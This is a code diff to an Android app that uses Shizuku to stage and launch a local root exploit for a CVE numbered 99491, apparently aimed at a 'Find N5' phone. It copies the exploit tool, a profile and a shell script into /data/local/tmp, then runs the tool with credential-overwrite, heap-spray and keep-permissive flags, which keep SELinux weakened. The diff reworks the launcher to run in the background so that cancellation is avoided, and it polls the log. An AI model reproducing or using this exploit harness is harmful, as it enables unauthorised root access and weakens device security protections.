@@ -1598,22 +1598,12 @@ public class MainActivity extends Activity {
         copyAsset(profileAsset, new File(dir, "profile.json"));
         String src = dir.getAbsolutePath();
         String work = "/data/local/tmp/cve99491_findn5";
+        String logPath = "/data/local/tmp/cve99491_run.log";
         String prepCmd = "rm -rf " + work + " && mkdir -p " + work
                 + " && cp '" + src + "/tool' " + work + "/tool"
                 + " && cp '" + src + "/profile.json' " + work + "/profile.json"
                 + " && cp '" + src + "/late-load.sh' " + work + "/late-load.sh"
                 + " && chmod 755 " + work + "/tool " + work + "/late-load.sh";
-        String prep = "";
-        for (int attempt = 0; attempt < 3; attempt++) {
-            if (attempt > 0) Thread.sleep(800);
-            prep = Shz.exec(new String[]{"/system/bin/sh", "-c", prepCmd},
-                    baseEnv, "/");
-            if (!prep.contains("Command cancelled by user")) break;
-        }
-        append("[*] 部署 99491 Find N5 资产: " + prep.trim());
-        if (prep.contains("__ERR__")) {
-            throw new Exception("99491 资产部署被取消，请重试并允许 Shizuku 命令");
-        }
         String shellCmd = "OUT=" + work + "/late-load.txt sh " + work + "/late-load.sh";
         String runCmd = "cd " + work
                 + " && CVE99491_SPRAY_UDP=1 CVE99491_KEEP_PERMISSIVE=1"
@@ -1622,8 +1612,34 @@ public class MainActivity extends Activity {
                 + " CVE99491_SHELL_CMD='" + shellCmd + "'"
                 + " ./tool --mode=real_cred --force-fire --spray 4096"
                 + " --spread 4096 300 --profile ./profile.json --workdir " + work
-                + " 2>&1; rc=$?; echo TOOL_RC=$rc; tail -n 200 tool.log 2>/dev/null; exit $rc";
-        return Shz.exec(new String[]{"/system/bin/sh", "-c", runCmd}, baseEnv, "/");
+                + " 2>&1";
+        /* Start prep + tool in the background.  A sync Shizuku exec of the
+         * whole chain was being cancelled with "Command cancelled by user"
+         * on some devices; the Timer path works because its exec returns
+         * immediately and the work runs in the background. */
+        String bgCmd = "rm -f " + logPath + "; ( " + prepCmd + " && " + runCmd
+                + "; echo TOOL_RC=$? ) > " + logPath + " 2>&1 & echo UHIDROOT_STARTED";
+        String launch = "";
+        for (int attempt = 0; attempt < 3; attempt++) {
+            if (attempt > 0) Thread.sleep(800);
+            launch = Shz.exec(new String[]{"/system/bin/sh", "-c", bgCmd},
+                    baseEnv, "/");
+            if (!launch.contains("Command cancelled by user")) break;
+        }
+        append("[*] 部署并启动 99491 Find N5: " + launch.trim());
+        if (!launch.contains("UHIDROOT_STARTED"))
+            throw new Exception("99491 启动失败: " + launch.trim());
+        String last = "";
+        for (int i = 0; i < 180; i++) {
+            Thread.sleep(2000);
+            String tail = Shz.exec(new String[]{"/system/bin/sh", "-c",
+                    "tail -n 200 " + logPath + " 2>/dev/null"}, baseEnv, "/");
+            if (!tail.contains("__ERR__") && !tail.trim().isEmpty())
+                last = tail;
+            if (tail.contains("TOOL_RC="))
+                break;
+        }
+        return last;
     }
 
     private String runTimer(String[] baseEnv) throws Exception {
